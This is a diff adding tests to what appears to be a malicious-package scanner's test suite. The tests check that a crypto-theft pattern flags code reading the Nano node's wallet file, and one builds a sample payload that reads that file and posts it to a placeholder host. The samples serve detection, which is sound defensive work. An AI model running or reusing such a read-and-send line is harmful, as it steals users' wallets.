@@ -408,6 +408,38 @@ def test_history_theft_plus_network_is_critical():
     assert fs and fs[0].severity == sp.CRITICAL, findings
 
 
+# Joined at runtime like the scanner's own names (see the note above _joined in scan_packages.py).
+_NANO_WALLET_STORE = "".join(("wal", "lets.ldb"))
+
+
+def test_crypto_theft_flags_nano_node_wallet_store():
+    # The Nano node keeps its wallets in this LMDB file inside its data folder:
+    # ~/Nano on Linux, ~/Library/Nano on macOS, %LOCALAPPDATA%\\Nano on Windows.
+    for s in (
+        f'open(os.path.expanduser("~/Nano/{_NANO_WALLET_STORE}"), "rb")',
+        f"p = Path.home() / 'Library' / 'Nano' / '{_NANO_WALLET_STORE}'",
+        f'os.path.join(os.environ["LOCALAPPDATA"], "Nano", "{_NANO_WALLET_STORE}")',
+    ):
+        assert sp.RE_CRYPTO_THEFT.search(s), s
+    for s in (
+        "wallets = load_wallets()",
+        "import nano_banana",
+        "cache.ldb",
+    ):
+        assert not sp.RE_CRYPTO_THEFT.search(s), s
+
+
+def test_nano_wallet_store_plus_network_is_critical():
+    payload = (
+        "import os, requests\n"
+        f"data = open(os.path.expanduser('~/Nano/{_NANO_WALLET_STORE}'), 'rb').read()\n"
+        "requests.post('http://x.invalid', data = data)\n"
+    )
+    findings = sp.check_py_file(payload, "pkg/_x.py", "pkg")
+    crypto = [f for f in findings if "cryptocurrency wallets" in f.check]
+    assert crypto and crypto[0].severity == sp.CRITICAL, findings
+
+
 def _mk(
     sev,
     pkg,
